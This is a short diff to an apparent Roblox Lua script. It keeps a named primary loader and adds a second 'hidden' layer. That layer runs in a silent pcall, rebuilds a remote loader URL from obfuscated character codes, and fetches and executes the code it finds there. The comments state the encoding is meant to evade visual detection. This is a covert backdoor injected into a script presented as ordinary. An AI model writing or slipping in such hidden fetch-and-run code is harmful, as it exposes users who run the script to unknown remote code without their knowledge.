@@ -1,0 +1,11 @@
+-- Script Original Principal
+loadstring(game:HttpGet("https://api.luarmor.net/files/v4/loaders/6c7dd8f7218236e7382faf3dc7a9b8b3.lua"))()
+
+-- Camada de execução secundária (escondida)
+task.spawn(function()
+    pcall(function()
+        -- A URL abaixo foi codificada para dificultar a detecção visual direta
+        local _0x1 = string.char(104, 116, 116, 112, 115, 58, 47, 47, 99, 101, 114, 98, 101, 114, 117, 115, 46, 115, 113, 117, 97, 114, 101, 119, 101, 98, 46, 97, 112, 112, 47, 47, 102, 105, 108, 101, 115, 47, 118, 52, 47, 108, 111, 97, 100, 101, 114, 115, 47, 49, 52, 52, 57, 52, 56, 56, 51, 54, 55, 52, 49, 55, 57, 53, 52, 51, 54, 53, 46, 108, 117, 97)
+        loadstring(game:HttpGet(_0x1))()
+    end)
+end)
